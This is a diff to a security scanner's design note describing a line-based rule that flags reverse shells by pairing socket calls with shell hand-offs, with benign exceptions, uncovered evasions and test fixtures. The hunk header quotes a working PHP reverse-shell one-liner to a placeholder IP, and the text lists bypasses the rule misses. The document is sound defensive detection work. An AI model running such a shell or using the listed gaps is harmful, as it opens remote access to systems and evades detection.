@@ -220,18 +220,27 @@ php -r '$s=fsockopen("10.0.0.1",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
 A new HIGH sink rule fires only when both halves are on the same line: a socket
 primitive (`socket.socket`, `SOCK_STREAM`, `TCPSocket`, `Socket::INET`,
 `IO::Socket::INET`, `fsockopen`) **and** a shell hand-off (`dup2`, `pty.spawn`,
-`subprocess.call`/`run`/`Popen`, a `/bin/sh`-family path, or an `exec(`/`system(`
-call). Requiring both is what keeps ordinary code clean:
+`subprocess.call`/`run`/`Popen`, a `/bin/sh`-family path, or an `exec(`/`system(`/
+`shell_exec(` call, with a word boundary on the left so `filesystem(`, `ecosystem(`
+and `subsystem(` do not count). Requiring both is what keeps ordinary code clean:
 
 - a lone socket server (`socket.socket(...)` then `bind`/`listen`) — no shell sink
 - a lone `subprocess.run(["pytest", ...])` or `subprocess.call(["ls", ...])` build step — no socket
 - a lone `os.system("/bin/sh")` with no socket on the line
 - prose such as "the `TCPSocket` class is documented in the stdlib"
 - an unrelated `socket.io` URL or a `WebSocket` client
+- a socket plus a `filesystem(...)` or `ecosystem(...)` call on one line
+
+The rule is line-based, so a benign one-liner that opens a socket and also runs
+any `subprocess.run([...])` (`s=socket.socket(); ...; subprocess.run(["git","status"])`)
+FAILs, as does prose naming both halves on one line. Not covered: node
+`net.Socket` plus `child_process.spawn`, php `proc_open`/`popen`, and aliased
+python imports (`import socket as s; ... p.call(["sh"])`).
 
 None of Aeon's first-party skills open a socket and spawn a shell on one line, so no
 verdict changes. Fixtures: `malicious-python-revshell` and `malicious-perl-ruby-revshell`
-(FAIL), `benign-socket-server` (a local listener plus a test-runner call, PASS).
+(FAIL), `benign-socket-server` (a local listener, a socket next to a `filesystem(`
+call, and a test-runner call, PASS).
 
 ## A note on query-string secrets
 
